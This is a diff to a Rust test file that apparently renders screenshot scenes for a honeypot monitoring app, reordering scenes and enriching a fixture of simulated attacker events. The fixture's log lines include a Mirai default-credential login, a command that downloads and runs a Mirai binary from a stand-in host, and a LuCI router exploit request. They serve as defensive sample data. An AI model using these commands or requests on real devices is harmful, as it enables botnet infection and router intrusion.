@@ -57,16 +57,20 @@ fn people(now: u64) -> String {
 
 fn log(now: u64) -> String {
     [
-        (900, 0, r#""kind":"scan","ports":[21,22,23,80,443,445],"count":1000,"tool":"nmap""#),
+        (900, 0, r#""kind":"scan","ports":[21,22,23,25,53,80,110,139,143,443,445,993,1433,3306,3389,5432],"count":1000,"tool":"nmap","seconds":21"#),
         (600, 23, r#""kind":"visit""#),
         (580, 23, r#""kind":"login","user":"root","password":"xc3511""#),
         (570, 23, r#""kind":"login","user":"admin","password":"admin","inside":true"#),
         (560, 23, r#""kind":"command","line":"cd /tmp; wget http://203.0.113.5/bins/mirai.mips -O x; chmod 777 x; ./x""#),
         (300, 3306, r#""kind":"query","text":"SHOW DATABASES""#),
-        (120, 80, r#""kind":"attack","line":"GET /cgi-bin/luci/;stok=/locale?form=country""#),
+        (121, 80, r#""kind":"attack","line":"GET /cgi-bin/luci/;stok=/locale?form=country","more":"Host: 192.168.1.9\nUser-Agent: Go-http-client/1.1\nAccept-Encoding: gzip""#),
+        (120, 80, r#""kind":"raw","data":"GET /cgi-bin/luci/;stok=/locale?form=country HTTP/1.1\r\nHost: 192.168.1.9\r\n","seconds":1,"received":131,"sent":412"#),
     ]
     .iter()
-    .map(|(ago, port, what)| format!(r#"{{"at":{},"port":{port},{what}}}"#, now - ago) + "\n")
+    .map(|(ago, port, what)| {
+        let from = if *port == 0 { "" } else { r#""from":"192.168.1.37:50412","# };
+        format!(r#"{{"at":{},"port":{port},{from}{what}}}"#, now - ago) + "\n"
+    })
     .collect()
 }
 
@@ -104,41 +108,50 @@ const fn scene(name: &'static str, people: bool, keys: &'static str) -> Scene {
 
 /// Settings opens on Name; Services, Telegram, SSH and the router follow.
 const SCENES: &[Scene] = &[
-    scene("1-off", false, ""),
-    scene("2-quiet", false, "enter"),
-    scene("3-attacked", true, "enter"),
-    scene("4-off-with-log", true, ""),
-    scene("5-log", true, "6"),
-    scene("6-log-empty", false, "6"),
-    scene("7-attacker", true, "6\nenter"),
-    scene("8-attacker-facts", true, "6\nenter\ndown\ndown\ndown\ndown"),
-    scene("9-events", true, "6\nenter\n7"),
-    scene("10-event", true, "6\nenter\n7\ndown\ndown\nenter"),
-    scene("11-attacker-menu", true, "6\nenter\n8"),
-    scene("12-delete", true, "6\nenter\ndelete"),
-    scene("13-export", true, "6\n6"),
-    scene("14-clear", true, "6\n8\ndown\nenter"),
-    scene("15-settings", true, "7"),
-    scene("16-name", true, "7\nenter"),
-    scene("17-services", true, "7\ndown\nenter"),
-    scene("18-custom", true, "7\ndown\nenter\nend\nenter"),
-    scene("19-telegram", true, "7\ndown\ndown\nenter"),
-    scene("20-token", true, "7\ndown\ndown\nenter\n7"),
-    scene("21-phone", true, "7\ndown\ndown\nenter\n5"),
-    scene("22-pair", true, "7\ndown\ndown\nenter\n7\ntoken"),
-    scene("23-connected", true, "7\ndown\ndown\nenter\nconnected"),
-    scene("24-settings-ssh", true, "7\nend"),
-    scene("25-replace-ssh", true, "7\ndown\ndown\ndown\nenter"),
-    scene("26-menu", true, "enter\n8"),
-    scene("27-help", true, "help"),
-    scene("28-no-helper", false, "enter"),
-    scene("30-ssh-set", true, "7\ndown\ndown\ndown\nenter\nenter"),
+    scene("01-off", false, ""),
+    scene("02-quiet", false, "enter"),
+    scene("03-attacked", true, "enter"),
+    scene("04-off-with-log", true, ""),
+    scene("05-log", true, "6"),
+    scene("06-log-empty", false, "6"),
     scene(
-        "31-ssh-swapped",
+        "07-log-bot",
         true,
-        "enter\n7\ndown\ndown\ndown\nenter\nenter",
+        "7\ndown\ndown\nenter\nconnected\nesc\nesc\n6",
     ),
-    scene("29-warning-no-helper", false, "enter\n7\nenter"),
+    scene("08-clear", true, "6\n8\ndown\nenter"),
+    scene("09-attacker", true, "6\nenter"),
+    scene("10-info", true, "6\nenter\n7"),
+    scene(
+        "11-info-end",
+        true,
+        "6\nenter\n7\ndown\ndown\ndown\ndown\ndown\ndown",
+    ),
+    scene("12-attacker-menu", true, "6\nenter\n8"),
+    scene("13-attacker-name", true, "6\nenter\n6"),
+    scene("14-delete", true, "6\nenter\ndelete"),
+    scene("15-event-attack", true, "6\nenter\nenter"),
+    scene("16-event-left", true, "6\nenter\ndown\nenter"),
+    scene(
+        "17-event-command",
+        true,
+        "6\nenter\ndown\ndown\ndown\nenter",
+    ),
+    scene("18-event-scan", true, "6\nenter\nend\nenter"),
+    scene("20-settings", true, "7"),
+    scene("21-name", true, "7\nenter"),
+    scene("22-services", true, "7\ndown\nenter"),
+    scene("23-custom", true, "7\ndown\nenter\nend\nenter"),
+    scene("24-fake-ssh", true, "7\ndown\ndown\ndown\nenter"),
+    scene("30-telegram", true, "7\ndown\ndown\nenter"),
+    scene("31-token", true, "7\ndown\ndown\nenter\n6"),
+    scene("32-pair", true, "7\ndown\ndown\nenter\n6\ntoken"),
+    scene("33-connected", true, "7\ndown\ndown\nenter\nconnected"),
+    scene("40-menu", true, "enter\n8"),
+    scene("41-help", true, "help"),
+    scene("42-no-helper", false, "enter"),
+    scene("43-settings-warning", false, "enter\n7"),
+    scene("44-warning", false, "enter\n7\nenter"),
 ];
 
 fn build(scene: &Scene, (w, h): (i32, i32), root: &Path) -> Driver {
@@ -167,7 +180,7 @@ fn build(scene: &Scene, (w, h): (i32, i32), root: &Path) -> Driver {
     let hive = Shared::new(env).unwrap();
     hive.pose_on(
         "192.168.1.9".parse().unwrap(),
-        scene.name.ends_with("no-helper"),
+        matches!(&scene.name[..2], "42" | "43" | "44"),
     );
     let mut d = Driver::sized(Home::new(hive.clone()), w, h);
     for k in scene.keys.lines() {
